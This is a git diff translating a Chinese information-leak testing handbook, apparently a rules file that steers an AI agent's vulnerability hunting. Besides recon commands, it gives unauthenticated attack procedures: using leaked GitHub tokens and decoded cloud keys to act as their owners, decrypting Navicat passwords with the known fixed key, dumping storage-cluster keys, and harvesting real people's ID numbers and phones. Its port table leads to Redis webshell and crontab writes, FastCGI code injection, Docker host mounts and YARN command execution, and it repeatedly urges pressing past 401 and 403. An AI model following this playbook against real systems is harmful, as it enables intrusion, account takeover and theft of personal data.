@@ -1,47 +1,47 @@
-> 写不写只认 `~/.grok/rules/vuln-report-format.md`。本篇测：版本/框架/health/无账密壳/指纹 → 继续挖完整账密、密钥、跨主体业务数据。抄到账密/云密钥/token：须假值对照，认钥枪带出身份或列表，再打不影响线上的只读例才交；手机号加解密钥不写。
-> 结构：本篇较短，可整篇开。中间件端口见了再打（§五），不是每站先扫端口。
+> Whether to write it up is decided only by `~/.grok/rules/vuln-report-format.md`. This file tests: version / framework / health / a shell without credentials / fingerprint → keep digging for the full credentials, keys, cross-principal business data. When you copy out credentials / a cloud key / a token: a false value control is required, a key-finding shot must bring out an identity or a list, then only a read-only example that does not affect the production line is handed over; a phone number plus the decryption key is not written.
+> Structure: this file is short, it can be opened in full. The middleware ports are attacked when you see them (§5), not a port scan first on every site.
 
-# 信息泄露测试手册
+# Information Leak Testing Handbook
 
-## 一、常见泄露点
+## I. Common Leak Points
 
-### 1.1 接口响应字段过多
+### 1.1 Too many fields in the interface response
 
 ```bash
-# 测试登录/用户信息接口是否返回敏感字段
+# Test whether the login / user info interface returns sensitive fields
 curl "https://target.com/api/user/info" \
   -H "Authorization: Bearer $TOKEN" | python3 -m json.tool
 
-# 关注字段:
+# Fields to watch:
 # password, passwordHash, salt
 # idCard, bankCard, realName
-# phone (未脱敏), email
+# phone (not masked), email
 # secretKey, apiKey, token
 # internal fields: is_admin, role, balance_internal
 ```
 
-### 1.2 错误信息泄露
+### 1.2 Error Message Leak
 
 ```bash
-# 发送畸形请求触发错误
+# Send a malformed request to trigger an error
 curl "https://target.com/api/user?id='"
 curl "https://target.com/api/user?id[]=1"
 
-# 关注响应中:
-# 数据库报错（SQL语句暴露）
-# Stack trace（代码路径暴露）
-# 内网 IP 地址
-# 框架/版本信息
+# Watch in the response:
+# Database errors (SQL statements exposed)
+# Stack trace (code paths exposed)
+# Internal IP addresses
+# Framework / version information
 ```
 
 ---
 
-## 二、文件/目录泄露
+## II. File / Directory Leak
 
-### 2.1 常见敏感路径
+### 2.1 Common sensitive paths
 
 ```bash
-# 开发遗留文件
+# Leftover development files
 /.git/config
 /.git/HEAD
 /.svn/entries
@@ -55,7 +55,7 @@ curl "https://target.com/api/user?id[]=1"
 /application.yml
 /web.config
 
-# 备份文件
+# Backup files
 /index.php.bak
 /index.php~
 /backup.zip
@@ -65,7 +65,7 @@ curl "https://target.com/api/user?id[]=1"
 /db.sql
 /database.sql
 
-# API 文档（可能泄露接口列表）
+# API documentation (may leak the interface list)
 /swagger-ui.html
 /api-docs
 /v2/api-docs
@@ -74,7 +74,7 @@ curl "https://target.com/api/user?id[]=1"
 /doc.html
 /redoc
 
-# 监控/运维端点
+# Monitoring / ops endpoints
 /actuator
 /actuator/env
 /actuator/mappings
@@ -84,16 +84,16 @@ curl "https://target.com/api/user?id[]=1"
 /info
 ```
 
-### 2.2 自动扫描
+### 2.2 Automated scanning
 
 ```bash
-# ffuf 批量检测
+# ffuf batch detection
 ffuf -u "https://target.com/FUZZ" \
   -w sensitive_paths.txt \
   -mc 200,301,302,403 \
   -t 30 -o leaks.json -of json
 
-# 从 ffuf 结果过滤 403（可能有内容但被拦截，值得深入）
+# Filter the 403 out of the ffuf results (there may be content behind the block, it is worth going deeper)
 cat leaks.json | python3 -c "
 import json, sys
 data = json.load(sys.stdin)
@@ -104,97 +104,97 @@ for r in data['results']:
 
 ---
 
-## 三、JS 文件信息泄露
+## III. Information Leak in JS Files
 
 ```bash
-# 从 JS 文件中提取敏感信息
-# 下载所有 JS 后搜索:
+# Extract the sensitive information from the JS files
+# After downloading all the JS, search:
 grep -rE "(apiKey|api_key|secret|password|token|ak|sk)\s*[=:]\s*['\"][^'\"]{8,}" *.js
 
-# AK/SK 泄露（云服务凭证）
-grep -E "AKID[A-Za-z0-9]{16,}" *.js       # 云厂商 AK 前缀
-grep -E "LTAI[A-Za-z0-9]{16,}" *.js       # 云厂商 AK 前缀
+# AK/SK leak (cloud service credentials)
+grep -E "AKID[A-Za-z0-9]{16,}" *.js       # cloud vendor AK prefix
+grep -E "LTAI[A-Za-z0-9]{16,}" *.js       # cloud vendor AK prefix
 grep -E "AKIA[A-Za-z0-9]{16,}" *.js       # AWS
-grep -E "[a-zA-Z0-9+/]{40}=" *.js         # 疑似 Base64 密钥
+grep -E "[a-zA-Z0-9+/]{40}=" *.js         # suspected Base64 key
 
-# GitHub PAT（文档/社区站常把贡献者插件的钥打进 bundle）
+# GitHub PAT (documentation / community sites often bake the key of a contributor plugin into the bundle)
 grep -oE "ghp_[A-Za-z0-9]{20,}" *.js
 grep -oE "github_pat_[A-Za-z0-9_]{20,}" *.js
 
 ```
 
-### 3.1 文档站 GitHub PAT
+### 3.1 GitHub PAT in a documentation site
 
-开源文档/社区前端为拉 GitHub org、贡献者、star 把头，常把 `ghp_` / `github_pat_` 打进打包 JS。
+An open source documentation / community frontend, in order to pull the GitHub org, the contributors and the star counts, often bakes `ghp_` / `github_pat_` into the bundled JS.
 
-不登录从 JS 抄出来：
+Copy it out of the JS without logging in:
 
 ```bash
 curl -s "https://api.github.com/user" -H "Authorization: token $PAT"
-# 对照：不带头应 401
+# Control: without the header it should be 401
 curl -s "https://api.github.com/user/repos?affiliation=owner&per_page=5" -H "Authorization: token $PAT"
 ```
 
-算成：me 是真人 login/姓名，且对该号仓 `permissions.admin=true`（能当这个 GitHub 号用）。官方 org 仓只有 pull 也要把个人仓 admin 写进危害。
+Counts as confirmed: me is a real person's login / name, and `permissions.admin=true` on that account's repos (it can be used as that GitHub account). If the official org repos only give pull, the personal repo admin must still be written into the impact.
 
-假点：钥已吊销；`/user` 401；只是 GitHub App 安装令牌读公开 org。密钥实值只进正式报告，不进本篇。
+False positives: the key has been revoked; `/user` returns 401; it is only a GitHub App installation token reading a public org. The real key value only goes into the formal report, not into this file.
 
-### viewer JS XOR 藏对象存储永久钥（短表有指针）
+### viewer JS XOR hides the object storage permanent key (there is a short table pointer)
 
-认：落地页/viewer JS 有 `usePrivateCode`（或同类函数名），`COS_TOKEN` 的 SECRET_ID/SECRET_KEY 不是明文 AKID。编码：前 16 个字符当循环 XOR 钥匙，后面一段 hex 解开才是永久 AK/SK。只 grep `AKID` 会当没钥。
+Recognise: the landing page / viewer JS has `usePrivateCode` (or a similar function name), the SECRET_ID/SECRET_KEY of `COS_TOKEN` are not a plaintext AKID. Encoding: the first 16 characters are the cyclic XOR key, a hex section behind them decodes into the permanent AK/SK. Grepping only for `AKID` makes you think there is no key.
 
-打（不登录）：解开后签 `云 STS 接口` **GetCallerIdentity**，再 `云 CAM 接口` **GetUserAppId**。ListBuckets 403 别停。
+Attack (without logging in): after decoding it, sign the `cloud STS interface` **GetCallerIdentity**, then the `cloud CAM interface` **GetUserAppId**. A ListBuckets 403 is not a reason to stop.
 
-算成：问出 AccountId/Uin/AppId。长期钥，不是几分钟过期的临时票。
+Counts as confirmed: AccountId/Uin/AppId comes out. A long-term key, not a temporary ticket that expires in a few minutes.
 
-假点：解开调云 API AuthFailure；`exampleValue` 解成 `hello_world` 占位。密钥实值只进正式报告，不进本篇。单站没中不删短表这行。
+False positives: the decoded call to the cloud API returns AuthFailure; `exampleValue` decodes into the `hello_world` placeholder. The real key value only goes into the formal report, not into this file. Not hitting it on a single site does not mean deleting this short table row.
 
-### 管理台 JS 写死 CI 仓钥（短表有指针）
+### Admin console JS hardcodes the CI repo key (there is a short table pointer)
 
-认：管理台前端 JS 写死 CI 的 `pipelineId` + base64 `auth`，且有未登录 trigger 口。
+Recognise: the admin console frontend JS hardcodes the CI `pipelineId` + a base64 `auth`, and there is a trigger endpoint that needs no login.
 
-打（不登录）：抄 auth 调 `Git 托管开放接口` open-api `DescribeMyDepots`；本站 trigger 只作对照。
+Attack (without logging in): copy the auth and call the `Git hosting open interface` open-api `DescribeMyDepots`; the trigger of this site is only a control.
 
-算成：列出他团队私有仓库名/HttpsUrl/ProjectId，或钥 scope 含 `depot_read` 且开放接口认钥。
+Counts as confirmed: the names / HttpsUrl / ProjectId of their team's private repositories are listed, or the key scope contains `depot_read` and the open interface accepts the key.
 
-假点：钥过期；仓是公开的；只有 trigger 回产品下线、没有证明钥还能列出私仓。密钥实值只进正式报告，不进本篇。单站没中不删短表这行。
+False positives: the key has expired; the repo is public; only the trigger says the product is offline, with no proof that the key can still list the private repos. The real key value only goes into the formal report, not into this file. Not hitting it on a single site does not mean deleting this short table row.
 
-### 文档 chunk 里的真实证件样例（短表有指针）
+### Real ID document samples in a documentation chunk (there is a short table pointer)
 
-认：开放平台文档中心；页面文档/分类口 401；入口 script 有 DocPage 动态 `import()` 的 `technical-document`（或同类文档 chunk）。不是「调试文档写死 AppSecret」那一行。
+Recognise: an open platform documentation center; the page document / category endpoints return 401; the entry script has the `technical-document` (or a similar documentation chunk) that DocPage `import()`s dynamically. It is not the "debug documentation hardcodes AppSecret" line.
 
-打（不登录）：文档 API 401 别停。跟首页 script → DocPage `import()` → 文档 chunk。抠样例请求/响应报文里的身份证、手机、姓名。过校验位才往下。
+Attack (without logging in): a 401 from the documentation API is not a reason to stop. Follow the homepage script → the DocPage `import()` → the documentation chunk. Pick out the ID card number, the phone and the name in the sample request / response messages. Only continue when the checksum passes.
 
-算成：过校验位的身份证 + 姓名/手机，对得上人。
+Counts as confirmed: an ID card number that passes the checksum + a name / phone that matches a real person.
 
-假点：张三/110101 占位；校验位不对的编造号；空 `appliIdNo` 模板；只有公开产品说明书没有样例报文。单站没中不删短表这行。证件实值只进正式报告。
+False positives: a Zhang San / 110101 placeholder; a made-up number whose checksum is wrong; an empty `appliIdNo` template; only a public product manual with no sample messages. Not hitting it on a single site does not mean deleting this short table row. The real ID value only goes into the formal report.
 
-### 匿名领签包里的连接配置（短表有指针）
+### Connection configuration in an anonymously claimed signed package (there is a short table pointer)
 
-认：企业软件中心人打开是登录页；另有领对象存储带签口不要 Cookie；或同站 `/download/`+软件文件名不要 Cookie；压缩包里是 Navicat `ncx`（连接名、Host、账号、`SavePassword` 密文）。首页 302 去登录墙时，**302 响应体里内联的领签函数也算入口**，别只看落地登录页。
+Recognise: opening the enterprise software center gives a login page; there is another object storage signed-claim endpoint that needs no Cookie; or on the same site `/download/` + the software file name needs no Cookie; inside the archive is a Navicat `ncx` (connection name, Host, account, `SavePassword` ciphertext). When the homepage 302s to a login wall, **the claim-signing function inlined in the 302 response body also counts as an entry point**, do not only look at the landing login page.
 
-打（不登录）：领签口把带签 URL 拿出来，Range GET 真 zip。**领签没有/要登录别停**：302 体或首页软件列表里的文件名，同站 `GET /download/{文件名}` 直下（乱填文件名常 302 回首页，对上名字才 200）。解出 `*.ncx`。Password 用 Navicat 12 固定钥匙 `libcckeylibcckey`、IV `libcciv libcciv` 做 AES-128-CBC，去掉 PKCS7。
+Attack (without logging in): take the signed URL out of the claim-signing endpoint, Range GET the real zip. **The claim-signing being missing / requiring a login is not a reason to stop**: with the file name from the 302 body or from the homepage software list, `GET /download/{file name}` on the same site downloads it directly (a random file name often 302s back to the homepage, only a matching name gives 200). Extract `*.ncx`. For the Password use Navicat 12's fixed key `libcckeylibcckey` and the IV `libcciv libcciv` with AES-128-CBC, drop PKCS7.
 
-算成：内网库 Host+账号+明文密。密钥实值只进正式报告。
+Counts as confirmed: the internal database Host + account + the plaintext password. The real key value only goes into the formal report.
 
-假点：包里只有公开客户端没有连接配置；密文解不开。单站没中不删短表这行。
+False positives: the package only has the public client and no connection configuration; the ciphertext does not decode. Not hitting it on a single site does not mean deleting this short table row.
 
-### 分布式文件 master 未授权用户钥（短表有指针）
+### Distributed file master exposes the user key without authorization (there is a short table pointer)
 
-认：公网 HTTP `/version` 出 `"Model":"master"`（分布式文件集群）。管理口不要登录。
+Recognise: the public HTTP `/version` returns `"Model":"master"` (a distributed file cluster). The management endpoints need no login.
 
-打（不登录）：
+Attack (without logging in):
 
-1. `GET /user/list` 拿 `access_key`+`secret_key`
-2. 对照：假 16 位 ak 打 `GET /user/akInfo?ak=` 应 `access key not exists`；真 ak 问出 `user_id`/user_type
-3. `GET /admin/getVol?name=` 看他用户业务卷（Owner / InodeCount）
+1. `GET /user/list` to get `access_key`+`secret_key`
+2. Control: a fake 16-digit ak hitting `GET /user/akInfo?ak=` should give `access key not exists`; the real ak gets out `user_id`/user_type
+3. `GET /admin/getVol?name=` to see his users' business volumes (Owner / InodeCount)
 
-算成：完整 AK/SK 且真钥问出身份/他用户业务卷。
+Counts as confirmed: a complete AK/SK and the real key gets out an identity / his users' business volumes.
 
-假点：只出版本/集群名没有钥；list 空；真假钥同一句；只有自己的空测试卷。密钥实值只进正式报告，不进本篇。单站没中不删短表这行。
+False positives: only the version / cluster name comes out with no key; the list is empty; the real and the fake key give the same sentence; only your own empty test volume. The real key value only goes into the formal report, not into this file. Not hitting it on a single site does not mean deleting this short table row.
 
 ```bash
-# 内网地址泄露
+# Internal address leak
 grep -oE "192\.168\.[0-9]{1,3}\.[0-9]{1,3}" *.js
 grep -oE "10\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}" *.js
 grep -oE "172\.(1[6-9]|2[0-9]|3[01])\.[0-9]{1,3}\.[0-9]{1,3}" *.js
@@ -202,55 +202,55 @@ grep -oE "172\.(1[6-9]|2[0-9]|3[01])\.[0-9]{1,3}\.[0-9]{1,3}" *.js
 
 ---
 
-## 四、特殊接口泄露
+## IV. Special Interface Leak
 
-### 4.1 分页接口越界
+### 4.1 Paging interface out of bounds
 
 ```bash
-# 大页码获取全量数据
+# A large page number fetches all the data
 ?page=99999&pageSize=1000
 ?offset=0&limit=99999
 
-# 导出接口未限制数量
+# The export interface does not limit the count
 /api/export/users?format=csv
 /api/export/orders?startTime=2020-01-01&endTime=2026-01-01
 ```
 
-### 4.2 搜索接口通配符
+### 4.2 Search interface wildcard
 
 ```bash
-# 模糊搜索获取全量数据
-?keyword=%         # URL 编码的 %，SQL LIKE 通配符
+# Fuzzy search fetches all the data
+?keyword=%         # the URL encoded %, the SQL LIKE wildcard
 ?keyword=*
-?keyword=.         # 部分系统
-?q=               # 空搜索返回所有
+?keyword=.         # some systems
+?q=               # an empty search returns everything
 ```
 
-### 4.3 GraphQL 自省
+### 4.3 GraphQL introspection
 
 ```bash
-# GraphQL 接口泄露 schema
+# The GraphQL interface leaks the schema
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __schema { types { name fields { name } } } }"}'
 
-# 如果返回完整 schema → 可能泄露未公开的接口和字段
+# If the full schema comes back → it may leak unpublished interfaces and fields
 ```
 
 ---
 
-## 五、中间件端口见了怎么打
+## V. How to attack the middleware ports when you see them
 
-> **见了才打。** 不是每站先 nmap 全端口。FOFA/进站/响应头已经露出这些端口或控制台，再按表走。打穿了按 `vuln-report-format` 落盘；health/版本壳继续跟账密，不要停在 PONG。
+> **Attack them only when you see them.** It is not an nmap of all the ports first on every site. When FOFA / entering the site / the response headers already expose these ports or consoles, follow the table. Once it is broken, write it to disk according to `vuln-report-format`; with a health / version shell keep following the credentials, do not stop at PONG.
 
-| 见什么 | 打哪 | 出什么算成 | 假点 / 转哪 |
+| What you see | What to attack | What counts as confirmed | False positives / where to go next |
 |--------|------|------------|-------------|
-| `:6379` Redis，无密码 `PING`→`PONG` | 写 webshell / crontab / `authorized_keys`（目录得是真 web 根或 cron）。SSRF 走到这口用 `gopher://`，见 `ssrf-test.md` | 命令跑起来，或读到业务库 | 有 `requirepass`；`CONFIG` 被 rename；只能 `PING` |
-| `:873` rsync 匿名 `rsync host::` 列出模块 | 下业务文件；模块可写再看能否写 cron | 拉到密钥/业务数据 | 空模块；只读且全是公开静态 |
-| `:9000` PHP-FPM/FastCGI 直接暴露 | FastCGI 包打已有 `.php`（`PHP_VALUE=auto_prepend_file=php://input`）。SSRF 用 gopherus fastcgi | 指定 PHP 被执行 | 只 Unix socket、外网 9000 不是 FPM |
-| `:8009` AJP | Ghostcat 读 `/WEB-INF/web.xml`。见 `path-traversal-lfi-test.md` §21 | 读到 web.xml / class | `secretRequired`；端口不是 AJP |
-| `:8088` Hadoop YARN UI | `POST /ws/v1/cluster/apps/new-application` 再提交带 `commands` 的 app | 集群里跑了你的命令 | 只要 UI 登录墙；提交 401 |
-| `:2375` Docker API | `GET /v1.24/containers/json`；能 create 再挂 `/:/host` | 列出容器或读到宿主机文件 | TLS 2376 无客户端证；只 version |
-| `/h2-console` | JDBC URL JNDI 或 `CREATE ALIAS`。见 `jndi-injection-test.md`「H2 Console」 | 命令跑起来 | 只本机能开 |
+| `:6379` Redis, no password, `PING`→`PONG` | write a webshell / crontab / `authorized_keys` (the directory has to be the real web root or cron). When SSRF reaches this port use `gopher://`, see `ssrf-test.md` | the command runs, or the business database is read | there is a `requirepass`; `CONFIG` has been renamed; only `PING` works |
+| `:873` rsync, anonymous `rsync host::` lists the modules | pull the business files; if the module is writable, check whether cron can be written | the keys / business data are pulled down | empty module; read-only and all public static |
+| `:9000` PHP-FPM/FastCGI exposed directly | a FastCGI package hits an existing `.php` (`PHP_VALUE=auto_prepend_file=php://input`). For SSRF use gopherus fastcgi | the given PHP is executed | only a Unix socket, port 9000 on the public network is not FPM |
+| `:8009` AJP | Ghostcat reads `/WEB-INF/web.xml`. See `path-traversal-lfi-test.md` §21 | web.xml / the class is read | `secretRequired`; the port is not AJP |
+| `:8088` Hadoop YARN UI | `POST /ws/v1/cluster/apps/new-application`, then submit an app with `commands` | your command runs inside the cluster | only a UI login wall; the submit returns 401 |
+| `:2375` Docker API | `GET /v1.24/containers/json`; if create works, then mount `/:/host` | the containers are listed or the host files are read | TLS 2376 without a client certificate; only version |
+| `/h2-console` | a JDBC URL JNDI or `CREATE ALIAS`. See `jndi-injection-test.md` "H2 Console" | the command runs | it only opens on the local machine |
 
-公网直接打和 SSRF 打内网是同一套 sink，差别只是入口。没这些端口不要为了本表去扫。
+Attacking the public network directly and attacking the internal network through SSRF are the same set of sinks, only the entry point differs. Without these ports do not scan for this table's sake.
